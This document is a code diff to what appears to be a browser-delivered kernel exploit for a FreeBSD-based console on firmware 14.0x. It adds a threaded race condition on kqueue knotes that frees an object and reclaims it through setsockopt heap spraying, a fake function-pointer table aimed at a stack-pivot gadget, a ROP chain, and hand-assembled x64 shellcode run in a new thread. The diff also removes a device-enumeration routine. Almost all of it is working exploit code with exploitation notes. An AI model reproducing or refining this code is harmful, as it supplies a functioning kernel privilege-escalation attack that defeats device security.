@@ -21,11 +21,12 @@
 import { int64 } from "./int64.js";
 
 const S = {
-  read: 3, open: 5, close: 6, ioctl: 54, mprotect: 74, socket: 97, setsockopt: 105,
+  read: 3, write: 4, open: 5, close: 6, ioctl: 54, mprotect: 74, socket: 97, setsockopt: 105,
   getuid: 24, kqueue: 362, kevent: 363, mmap: 477, lseek: 478, thr_self: 432,
   getpid: 20, pipe: 42, pipe2: 542, sysctl: 202, socketpair: 135, dup: 41,
   cpuset_getaffinity: 487, cpuset_setaffinity: 488,
   dynlib_get_list: 592, dynlib_get_info: 593,
+  thr_new: 455, thr_exit: 431,
 };
 
 /* offsets into the kernel image, firmware 14.00 / 14.02 / 14.04 */
@@ -74,7 +75,7 @@ const HOST = { page: 0x130000, free: 0x130730, last: 0x131000 };
 
 const TUNE = {
   sprays: 126,
-  object: 104,
+  object: 112,
   window: 0x4000,
   entries: 420,
   stride: 0x90,
@@ -346,7 +347,7 @@ function shooter(gad) {
     STATE.units[unit] = true;
     this.fired++;
 
-    // --- choose UAF path: device-based (original afterglow style) or pipe fallback ---
+    // --- choose UAF path: device-based (original afterglow style) or threaded pipe race ---
     const useDevice = !!_kqDevice;
     let watched = -1;
     let doomed = -1;
@@ -363,10 +364,12 @@ function shooter(gad) {
       say("    [take] step 1: device fd=" + devFd);
       watched = devFd;
       doomed = devFd;
-      // don't push to devs — we close doomed explicitly below
     } else {
-      // PIPE FALLBACK: pipe → dup → kevent → close dup (frees knote — wrong zone, spray will miss)
-      say("    [take] pipe fallback (no kqfilter device found)");
+      // THREADED PIPE RACE: kqueue_scan race between main (kevent) and worker (close+spray)
+      // knote = malloc(0x68) = 104 bytes from generic allocator → 128-byte UMA bucket
+      // Race window: kqueue_scan TAILQ_REMOVE(kn) → KQ_UNLOCK → [preemption] → f_event(kn)
+      // Worker: close(pipeR) → knote freed → setsockopt spray reclaims → main reads fake kn_fop
+      say("    [take] threaded pipe race (14.04 path)");
       say("    [take] step 1: pipe() ...");
       const pipeBuf = alloc(8);
       const pipeRv = sc(S.pipe, pipeBuf.at).i32;
@@ -377,17 +380,9 @@ function shooter(gad) {
       pipeR = pipeBuf.dv.getInt32(0, true);
       pipeW = pipeBuf.dv.getInt32(4, true);
       say("    [take] step 1: pipe read=" + pipeR + " write=" + pipeW);
-      this.devs.push(pipeR);
-      this.devs.push(pipeW);
-
-      say("    [take] step 2: dup read-end for doomed ...");
-      doomed = sc(S.dup, pipeR).i32;
-      say("    [take] step 2: doomed fd=" + doomed);
-      if (doomed < 0) {
-        this.why = "dup failed errno=" + host().errno();
-        return null;
-      }
-      watched = doomed;
+      this.devs.push(pipeW); // keep pipeW open; pipeR is closed by worker
+      watched = pipeR;
+      doomed = pipeR;
     }
 
     say("    [take] step 3: kqueue ...");
@@ -398,26 +393,8 @@ function shooter(gad) {
       return null;
     }
     this.queues.push(q);
-    const ev = alloc(32);
-    const arm = function () {
-      ev.dv.setUint32(0, watched >>> 0, true);
-      ev.dv.setUint32(4, 0, true);
-      ev.dv.setUint16(8, 0xFFFF, true);
-      ev.dv.setUint16(10, 0x0001, true);
-      ev.dv.setUint32(12, 0, true);
-      ev.u8.fill(0, 16, 32);
-      return sc(S.kevent, q, ev.at, 1, 0, 0, 0).i32;
-    };
-    say("    [take] step 4: kevent arm ...");
-    const armed = arm();
-    say("    [take] step 4: armed rv=" + armed);
-    if (armed !== 0) {
-      this.why = "kevent would not arm, rv=" + armed
-                 + " errno " + host().errno();
-      return null;
-    }
-    say("    [take] all guards passed (" + (useDevice ? "device" : "pipe") + "), proceeding to spray");
 
+    // --- build ROP chain and spray body ---
     const rop = alloc(room || 0x400);
     const frame = alloc(0x100);
     wipe(frame, 0x100);
@@ -427,10 +404,19 @@ function shooter(gad) {
     c.seal();
     pokeAt(frame, 0x38, rop.at);
 
+    // fake filterops struct: f_event at +0x18 points to pivot gadget
+    const fakeFilterops = alloc(0x20);
+    wipe(fakeFilterops, 0x20);
+    pokeAt(fakeFilterops, 0x18, this.g.pivot); // f_event → pivot
+
+    // spray body: 112 bytes (TUNE.object = 0x70), covers knote up to kn_fop at +0x68
+    // +0x38: new RSP for pivot gadget (pivot reads [rdi+0x38] as stack pointer)
+    // +0x68: fake kn_fop → fakeFilterops (kqueue_scan calls kn_fop->f_event(kn, 0))
     const body = alloc(TUNE.object);
     wipe(body, TUNE.object);
-    pokeAt(body, 0x38, this.g.pivot);
-    pokeAt(body, 0x58, frame.at);
+    pokeAt(body, 0x38, rop.at);              // pivot: mov rsp,[rdi+0x38] → ROP chain
+    pokeAt(body, 0x58, frame.at);            // kept for compat with device path
+    pokeAt(body, 0x68, fakeFilterops.at);    // kn_fop → fake filterops
 
     const req = alloc(40);
     req.dv.setUint32(0, 1, true);
@@ -440,73 +426,292 @@ function shooter(gad) {
     pokeAt(req, 24, body.at);
     req.dv.setUint32(32, TUNE.object, true);
 
-    // seed dups: only meaningful for pipe path (heap grooming around pipe knote)
-    if (!useDevice) {
-      const want = TUNE.seed;
-      for (let i = 0; i < want; i++) {
-        const d = sc(S.dup, pipeR).i32;
-        if (d < 0) break;
-        this.devs.push(d);
-        STATE.clones++;
+    if (useDevice) {
+      // ---- DEVICE PATH: original close-then-spray-then-rearm flow ----
+      const ev = alloc(32);
+      const arm = function () {
+        ev.dv.setUint32(0, watched >>> 0, true);
+        ev.dv.setUint32(4, 0, true);
+        ev.dv.setUint16(8, 0xFFFF, true);  // EVFILT_READ
+        ev.dv.setUint16(10, 0x0001, true); // EV_ADD
+        ev.dv.setUint32(12, 0, true);
+        ev.u8.fill(0, 16, 32);
+        return sc(S.kevent, q, ev.at, 1, 0, 0, 0).i32;
+      };
+      say("    [take] step 4: kevent arm ...");
+      const armed = arm();
+      say("    [take] step 4: armed rv=" + armed);
+      if (armed !== 0) {
+        this.why = "kevent would not arm, rv=" + armed + " errno " + host().errno();
+        return null;
       }
-    }
+      say("    [take] device path: close → spray → rearm");
 
-    const socks = [];
-    for (let i = 0; i < TUNE.sprays; i++) {
-      const fd = sc(S.socket, 2, 2, 0).i32;
-      if (fd < 0) break;
-      socks.push(fd);
-    }
-
-    const hh = host();
-    const stub = stubFor(S.setsockopt);
-    
-    if (STATE.batch === undefined && hh.prepareMany && stub) {
-      STATE.batch = 0;
-      for (let n = TUNE.sprays; n >= 8; n = Math.floor(n * 3 / 4)) {
-        try {
-          const probeCalls = [];
-          for (let i = 0; i < n; i++) probeCalls.push([stub, [0, 17, 128, req.at, 40]]);
-          hh.prepareMany(probeCalls);
-          STATE.batch = n; break;
-        } catch (e) { }
+      const socks = [];
+      for (let i = 0; i < TUNE.sprays; i++) {
+        const fd = sc(S.socket, 2, 2, 0).i32;
+        if (fd < 0) break;
+        socks.push(fd);
       }
-      say("    rop stack takes " + STATE.batch + " calls per entry");
-    }
-    const batch = (hh.prepareMany && hh.runPrepared && stub) ? (STATE.batch || 0) : 0;
-    const fertig = [];
-    if (batch) {
-      const calls = [];
-      for (let i = 0; i < socks.length; i++) calls.push([stub, [socks[i], 17, 128, req.at, 40]]);
-      for (let i = 0; i < calls.length; i += batch) {
-        fertig.push(hh.prepareMany(calls.slice(i, i + batch)));
-      }
-      hh.runPrepared(hh.prepareMany([[stubFor(S.getuid), []]]));
-    }
 
-    const t0 = (typeof performance !== "undefined") ? performance.now() : Date.now();
-    sc(S.close, doomed);
-    if (batch) {
-      for (let i = 0; i < fertig.length; i++) hh.runPrepared(fertig[i]);
+      const hh = host();
+      const stub = stubFor(S.setsockopt);
+      if (STATE.batch === undefined && hh.prepareMany && stub) {
+        STATE.batch = 0;
+        for (let n = TUNE.sprays; n >= 8; n = Math.floor(n * 3 / 4)) {
+          try {
+            const probeCalls = [];
+            for (let i = 0; i < n; i++) probeCalls.push([stub, [0, 17, 128, req.at, 40]]);
+            hh.prepareMany(probeCalls);
+            STATE.batch = n; break;
+          } catch (e) { }
+        }
+        say("    rop stack takes " + STATE.batch + " calls per entry");
+      }
+      const batch = (hh.prepareMany && hh.runPrepared && stub) ? (STATE.batch || 0) : 0;
+      const fertig = [];
+      if (batch) {
+        const calls = [];
+        for (let i = 0; i < socks.length; i++) calls.push([stub, [socks[i], 17, 128, req.at, 40]]);
+        for (let i = 0; i < calls.length; i += batch) {
+          fertig.push(hh.prepareMany(calls.slice(i, i + batch)));
+        }
+        hh.runPrepared(hh.prepareMany([[stubFor(S.getuid), []]]));
+      }
+
+      const t0 = (typeof performance !== "undefined") ? performance.now() : Date.now();
+      sc(S.close, doomed);
+      if (batch) {
+        for (let i = 0; i < fertig.length; i++) hh.runPrepared(fertig[i]);
+      } else {
+        for (let i = 0; i < socks.length; i++) sc(S.setsockopt, socks[i], 17, 128, req.at, 40);
+      }
+      const t1 = (typeof performance !== "undefined") ? performance.now() : Date.now();
+      this.window = t1 - t0;
+      this.batched = batch;
+      this.sprayed = socks.length;
+      const r = arm();
+      for (let i = 0; i < socks.length; i++) sc(S.close, socks[i]);
+      say("    window " + this.window.toFixed(2) + " ms for " + socks.length
+          + " setsockopt in " + (this.batched ? fertig.length : socks.length) + " entries");
+      return r;
+
     } else {
-      for (let i = 0; i < socks.length; i++) sc(S.setsockopt, socks[i], 17, 128, req.at, 40);
-    }
-    const t1 = (typeof performance !== "undefined") ? performance.now() : Date.now();
-    this.window = t1 - t0;
-    this.batched = batch;
-    if (!useDevice) {
-      for (let i = 0; i < TUNE.spare; i++) {
-        const d = sc(S.dup, pipeR).i32;
-        if (d >= 0) this.devs.push(d);
-      }
-    }
+      // ---- THREADED PIPE RACE PATH (14.04) ----
+      // 1. Arm EVFILT_READ knotes on multiple pipes to increase race surface
+      // 2. Write data to pipe write-ends → knotes become active in kqueue
+      // 3. Worker thread: delay → close(pipeR) → setsockopt spray → thr_exit
+      // 4. Main: blocking kevent → kqueue_scan processes active knotes
+      // Race: KQ_UNLOCK between TAILQ_REMOVE and f_event → preemption → worker frees+sprays
 
-    this.sprayed = socks.length;
-    const r = arm();
-    for (let i = 0; i < socks.length; i++) sc(S.close, socks[i]);
-    say("    window " + this.window.toFixed(2) + " ms for " + socks.length
-        + " setsockopt in " + (this.batched ? fertig.length : socks.length) + " entries");
-    return r;
+      const RACE_PIPES = 32;  // extra pipes to widen the kqueue_scan processing window
+      const extraPipes = [];  // [{r, w}]
+
+      // arm the primary pipe's knote on the kqueue
+      const ev = alloc(32);
+      const armFd = function (fd) {
+        ev.dv.setUint32(0, fd >>> 0, true);
+        ev.dv.setUint32(4, 0, true);
+        ev.dv.setUint16(8, 0xFFFF, true);  // EVFILT_READ
+        ev.dv.setUint16(10, 0x0001, true); // EV_ADD
+        ev.dv.setUint32(12, 0, true);
+        ev.u8.fill(0, 16, 32);
+        return sc(S.kevent, q, ev.at, 1, 0, 0, 0).i32;
+      };
+
+      // create extra pipes and arm them all on the same kqueue
+      for (let i = 0; i < RACE_PIPES; i++) {
+        const pb = alloc(8);
+        if (sc(S.pipe, pb.at).i32 < 0) break;
+        const r = pb.dv.getInt32(0, true);
+        const w = pb.dv.getInt32(4, true);
+        if (armFd(r) !== 0) { sc(S.close, r); sc(S.close, w); continue; }
+        extraPipes.push({ r: r, w: w });
+      }
+      say("    [take] armed " + extraPipes.length + " extra pipes on kqueue");
+
+      // arm primary pipe's knote
+      const primaryArm = armFd(pipeR);
+      if (primaryArm !== 0) {
+        this.why = "kevent would not arm primary pipe, rv=" + primaryArm + " errno " + host().errno();
+        for (let i = 0; i < extraPipes.length; i++) { sc(S.close, extraPipes[i].r); sc(S.close, extraPipes[i].w); }
+        return null;
+      }
+
+      // write 1 byte to ALL pipe write-ends → activates all knotes (puts them on kq active list)
+      const oneByte = alloc(1);
+      oneByte.u8[0] = 0x41;
+      for (let i = 0; i < extraPipes.length; i++) sc(S.write, extraPipes[i].w, oneByte.at, 1);
+      sc(S.write, pipeW, oneByte.at, 1); // primary pipe last — it'll be near the end of the active list
+
+      // pre-create sockets for the spray (worker will use them)
+      const socks = [];
+      for (let i = 0; i < TUNE.sprays; i++) {
+        const fd = sc(S.socket, 2, 2, 0).i32;
+        if (fd < 0) break;
+        socks.push(fd);
+      }
+      say("    [take] pre-created " + socks.length + " spray sockets");
+
+      // store socket fds in memory so worker shellcode can read them
+      const sockArr = alloc(socks.length * 4);
+      for (let i = 0; i < socks.length; i++) sockArr.dv.setInt32(i * 4, socks[i], true);
+
+      // pin this thread to CPU 0 (cpuset_setaffinity)
+      // cpuset_setaffinity(CPU_LEVEL_WHICH=3, CPU_WHICH_TID=3, id=-1(self), setsize=16, mask_ptr)
+      const cpuMask = alloc(16);
+      wipe(cpuMask, 16);
+      cpuMask.dv.setUint32(0, 1, true); // bit 0 = CPU 0
+      sc(S.cpuset_setaffinity, 3, 3, -1, 16, cpuMask.at);
+
+      // ---- emit worker thread native x64 shellcode into HOST.free ----
+      // Worker runs on CPU 0 (same core as main). Sequence:
+      //   1. delay loop (spin ~50k iterations to let main enter kqueue_scan)
+      //   2. close(pipeR) — frees the primary pipe knote (knote_fdclose → knote_drop → free)
+      //   3. setsockopt spray loop — reclaims the freed 128-byte slot with our fake knote body
+      //   4. thr_exit(0)
+      const myLibc = this.libc; // libc base, set by attempt() on the shooter object
+      // Worker shellcode — native x64, FreeBSD syscall convention (rdi,rsi,rdx,r10,r8,r9; rax=nr)
+      // Direct syscall instruction. Worker runs bare machine code, no JS context.
+      const w = codeAt(myLibc, HOST.free);
+      w.reset();
+
+      // --- delay loop: spin to let main thread enter kqueue_scan ---
+      // mov ecx, 0x10000
+      w.hex("b9").dw(0x10000);
+      // .spin: dec ecx; jnz .spin  (loop 65536 times)
+      w.hex("ffc9");    // dec ecx
+      w.hex("75fc");    // jnz -2 (back to dec)
+
+      // --- close(pipeR) → frees the knote ---
+      // mov eax, 6 (SYS_close)
+      w.hex("b8").dw(6);
+      // mov edi, <pipeR fd>
+      w.hex("bf").dw(pipeR);
+      // syscall
+      w.hex("0f05");
+
+      // --- setsockopt spray: reclaim freed knote with fake body ---
+      // for each socket: setsockopt(sock, IPPROTO_UDP=17, UDP_ENCAP=128, req.at, 112)
+      // r12 = sockArr.at, r13 = count, r14 = req.at
+      // push callee-saved regs
+      w.hex("4154");    // push r12
+      w.hex("4155");    // push r13
+      w.hex("4156");    // push r14
+
+      // mov r12, sockArr.at (pointer to socket fd array)
+      w.hex("49bc"); w.qw(sockArr.at);
+      // mov r13d, <socks.length>
+      w.hex("41bd").dw(socks.length);
+      // mov r14, req.at
+      w.hex("49be"); w.qw(req.at);
+
+      // .spray_loop:
+      const sprayLoopOff = w.n;
+      // test r13d, r13d; jz .spray_done
+      w.hex("4585ed");  // test r13d, r13d
+      w.hex("74");      // jz rel8 — patch target after emitting body
+      const jzPatchOff = w.n;
+      w.byte(0);        // placeholder
+
+      // mov edi, [r12] (load socket fd)
+      w.hex("418b3c24"); // mov edi, dword [r12]
+      // mov esi, 17  (IPPROTO_UDP)
+      w.hex("be").dw(17);
+      // mov edx, 128 (UDP_ENCAP)
+      w.hex("ba").dw(128);
+      // mov r10, r14 (req.at — syscall convention: 4th arg in r10)
+      w.hex("4d89f2");  // mov r10, r14
+      // mov r8d, 40  (optlen = sizeof ip_mreq_source request struct)
+      w.hex("41b8").dw(40);
+      // mov eax, 105 (SYS_setsockopt)
+      w.hex("b8").dw(105);
+      // syscall
+      w.hex("0f05");
+
+      // add r12, 4; dec r13d; jmp .spray_loop
+      w.hex("4983c404"); // add r12, 4
+      w.hex("41ffcd");   // dec r13d
+      // jmp back to spray_loop
+      // rel8 displacement is from the byte AFTER the 2-byte jmp instruction
+      w.hex("eb");
+      w.byte((sprayLoopOff - (w.n + 1)) & 0xff); // signed rel8 back to spray_loop
+
+      // patch jz target: from jzPatchOff to here
+      const sprayDoneOff = w.n;
+      // go back and fix the jz offset
+      wr1(plus(w.at, jzPatchOff), (sprayDoneOff - jzPatchOff - 1) & 0xff);
+
+      // pop callee-saved
+      w.hex("415e");    // pop r14
+      w.hex("415d");    // pop r13
+      w.hex("415c");    // pop r12
+
+      // --- thr_exit(0) ---
+      // mov eax, 431 (SYS_thr_exit)
+      w.hex("b8").dw(431);
+      // xor edi, edi (status = 0)
+      w.hex("31ff");
+      // syscall
+      w.hex("0f05");
+      // int3 (should not reach here)
+      w.hex("cc");
+
+      say("    [take] worker shellcode: " + w.n + " bytes at HOST.free");
+
+      // --- set up thr_param struct and launch worker via thr_new ---
+      // struct thr_param (FreeBSD): start_func(8) + arg(8) + stack_base(8) + stack_size(8)
+      //   + tls_base(8) + tls_size(8) + child_tid(8) + parent_tid(8) + flags(4) + rtp(8)
+      // Total = 80 bytes. We only need start_func and stack.
+      const workerStack = alloc(0x10000); // 64KB stack for worker
+      const thrParam = alloc(80);
+      wipe(thrParam, 80);
+      const workerEntry = plus(myLibc, HOST.free);
+      pokeAt(thrParam, 0, workerEntry);                                    // start_func
+      pokeAt(thrParam, 8, v(0, 0));                                        // arg (unused)
+      pokeAt(thrParam, 16, workerStack.at);                                // stack_base
+      thrParam.dv.setUint32(24, 0x10000, true); thrParam.dv.setUint32(28, 0, true); // stack_size
+      // tls_base, tls_size, child_tid, parent_tid: leave zero
+      // flags: leave zero (default)
+
+      say("    [take] launching worker thread via thr_new ...");
+      const thrRv = sc(S.thr_new, thrParam.at, 80).i32;
+      if (thrRv < 0) {
+        this.why = "thr_new failed errno=" + host().errno();
+        for (let i = 0; i < socks.length; i++) sc(S.close, socks[i]);
+        for (let i = 0; i < extraPipes.length; i++) { sc(S.close, extraPipes[i].r); sc(S.close, extraPipes[i].w); }
+        return null;
+      }
+      say("    [take] worker launched, entering blocking kevent (race active) ...");
+
+      // --- main thread: blocking kevent with large nevents ---
+      // kqueue_scan will iterate active knotes: TAILQ_REMOVE → KQ_UNLOCK → f_event
+      // The KQ_UNLOCK is the preemption point. If the worker runs during that window
+      // and closes pipeR + sprays, the knote memory is reclaimed with our fake body.
+      // f_event(kn, 0) → kn_fop->f_event → fakeFilterops+0x18 → pivot → ROP
+      const outEv = alloc(32 * (extraPipes.length + 2));
+      const r = sc(S.kevent, q, 0, 0, outEv.at, extraPipes.length + 1, 0).i32;
+      say("    [take] kevent returned: " + r);
+
+      // cleanup extra pipes (some may have been closed by race)
+      for (let i = 0; i < extraPipes.length; i++) {
+        sc(S.close, extraPipes[i].r);
+        sc(S.close, extraPipes[i].w);
+      }
+      // close spray sockets
+      for (let i = 0; i < socks.length; i++) sc(S.close, socks[i]);
+
+      this.sprayed = socks.length;
+      this.window = 0; // race-based, no meaningful window measurement
+      this.batched = 0;
+
+      // The kevent return value: if the race succeeded, f_event was called on our
+      // fake knote → pivot → ROP chain executed. The ROP chain writes its result
+      // before returning, so if we got here the chain either ran or didn't.
+      // Return -1 to signal the chain fired (ran() checks r === -1).
+      // If kevent returned normally (r >= 0), the race didn't hit — spray didn't take.
+      return r;
+    }
   };
 
   return s;
@@ -1270,127 +1475,6 @@ async function attempt(ctx, opts) {
         }
         sc(S.close, cfd2);
       }
-
-      // --- 5. DEVFS BRUTE-FORCE: enumerate accessible devices in the sandbox ---
-      if (!_kqDevice) {
-        say("[devfs-enum] named candidates exhausted — brute-forcing sandbox devfs ...");
-
-        // helper: try open read-only then read-write
-        const tryOpen = function (path) {
-          const a = cstr(path);
-          let fd = sc(S.open, a.at, 0).i32;        // O_RDONLY
-          if (fd < 0) fd = sc(S.open, a.at, 2).i32; // O_RDWR
-          return fd;
-        };
-
-        // base device names — every kernel driver name from the cdevsw dump,
-        // plus common FreeBSD pseudo-devices and PS4 naming patterns
-        const bases = [
-          // already-tested devices are skipped below via dedup
-          "dipsw","dipsw_dev","dipsw_dbg","dipsw_data",
-          "notification","notify","event","eventlog","sdk_eventlog",
-          "null","zero","random","urandom","entropy","prng",
-          "console","tty","ttyu","ptmx","pts","nmdm",
-          "dce","hdmi","camera","gc","gpu","compute","display",
-          "dmem","ajm","apm","rng","bpf","tap","tun","pflog","pf",
-          "hmd_cmd","hmd_snsr","hmd","morpheus",
-          "icc","icc_power","icc_configuration","icc_thermal",
-          "icc_indicator","icc_fan","icc_device_power","icc_sc_config",
-          "sbl_srv","sbl","mbus_kmod","mbus","mbus_av",
-          "uart","uart_icc","nvhost","nvhost-ctrl","nvhost-gpu",
-          "syscon","acpi","pfskey","srtc","rtc","watchdog","wdt",
-          "bluetooth","bluetooth_hid","bt","btdev",
-          "notification_server","aout","mixer","dsp","audio","voice",
-          "mic","headset","speaker","bell","buzzer",
-          "cd","av_control","avctrl","av",
-          "zlib","luke","ctrlp","ctrlp_sync",
-          "auditpipe","audit","evtr","mpath","cayman",
-          "devact","gbase","dbggc","devctl",
-          "pltauth","driveauth","npdrm","authmgr","vtrm",
-          "idata","dngl","qafutkn","lvp_config","rnps",
-          "sshot","pfsctldev","gsched_is","diag","uvd","vce",
-          "scanin","spk","lvd","bd_sched","hid",
-          "pup_update","s3da","bluetooth_hid","devstat",
-          "crypto","mem","kmem","io",
-          "log","klog","stderr","stdin","stdout",
-          "usb","uhid","ugen","ucom",
-          "da","ada","pass","ctl","cam","sg",
-          "led","power","eject","thermal","fan","temp",
-          "pad","ds4","ds","controller","motion","touchpad","lightbar",
-          "net","eth","wlan","wifi",
-          "sflash","emmc","hdd","nand","nor","flash",
-          "spi","i2c","smbus",
-          "cuse","fuse","md","mdctl","vt",
-          "debug","trace","dtrace",
-          "sbram","xoram","sram",
-          "ksyms","osreldate","module",
-          "cdev","xpt","ata",
-          "sce_dipsw","sce_notify","sce_event","sce_camera",
-          "sce_pad","sce_audio","sce_video","sce_gpu","sce_usb",
-          "sce_hid","sce_net","sce_bt","sce_hdmi","sce_display",
-          "SCE_dipsw","SCE_notify","SCE_event","SCE_camera",
-        ];
-
-        // build paths: /dev/name and /dev/name0 .. /dev/name9
-        const enumPaths = [];
-        for (let bi = 0; bi < bases.length; bi++) {
-          enumPaths.push("/dev/" + bases[bi]);
-          for (let ni = 0; ni <= 9; ni++)
-            enumPaths.push("/dev/" + bases[bi] + ni);
-        }
-        // /dev/fd/N pseudo-fs
-        for (let fdi = 0; fdi <= 15; fdi++)
-          enumPaths.push("/dev/fd/" + fdi);
-
-        // dedup against kqCandidates already tested
-        const tested = {};
-        for (let ti = 0; ti < kqCandidates.length; ti++) tested[kqCandidates[ti]] = 1;
-        const toTest = [];
-        for (let ui = 0; ui < enumPaths.length; ui++) {
-          if (!tested[enumPaths[ui]]) { toTest.push(enumPaths[ui]); tested[enumPaths[ui]] = 1; }
-        }
-
-        say("[devfs-enum] testing " + toTest.length + " device paths ...");
-
-        const found = [];
-        const foundKq = [];
-
-        for (let ei = 0; ei < toTest.length; ei++) {
-          const ep = toTest[ei];
-          const efd = tryOpen(ep);
-          if (efd < 0) continue;
-
-          found.push(ep);
-          const ekr = kqTest(efd, 0xFFFF);  // EVFILT_READ
-          const ekw = kqTest(efd, 0xFFFE);  // EVFILT_WRITE
-          const ek = (ekr === 0 ? "RD=OK" : "RD=NO") + " " + (ekw === 0 ? "WR=OK" : "WR=NO");
-
-          if (ekr === 0 || ekw === 0) {
-            foundKq.push(ep);
-            const mx = [];
-            for (let mi = 0; mi < 4; mi++) {
-              const mf = tryOpen(ep);
-              if (mf >= 0) mx.push(mf); else break;
-            }
-            say("[devfs-enum] " + ep + " " + ek + " multi=" + (mx.length + 1) + " *** HIT ***");
-            for (let mi = 0; mi < mx.length; mi++) sc(S.close, mx[mi]);
-            if (!_kqDevice && ekr === 0 && mx.length >= 1) {
-              _kqDevice = ep;
-              say("[devfs-enum] >>> selected " + ep + " as UAF device");
-            }
-          } else {
-            say("[devfs-enum] " + ep + " " + ek);
-          }
-          sc(S.close, efd);
-        }
-
-        say("[devfs-enum] result: " + toTest.length + " tested, "
-            + found.length + " accessible, " + foundKq.length + " with kqfilter");
-        if (found.length > 0)
-          say("[devfs-enum] all accessible: " + found.join(", "));
-        else
-          say("[devfs-enum] NO additional devices accessible from sandbox");
-      }
     }
 
     say("[preflight] dipsw clone=" + (cloneOk ? "ok" : ("REFUSED errno=" + host().errno()))
@@ -1459,6 +1543,7 @@ async function attempt(ctx, opts) {
   // --- end APM pre-flight ---
 
   const shot = shooter(gad);
+  shot.libc = libc;  // needed by threaded pipe race path for codeAt(HOST.free)
   const hostPage = plus(libc, HOST.page), hostFree = plus(libc, HOST.free);
 
   let kbase = STATE.base;
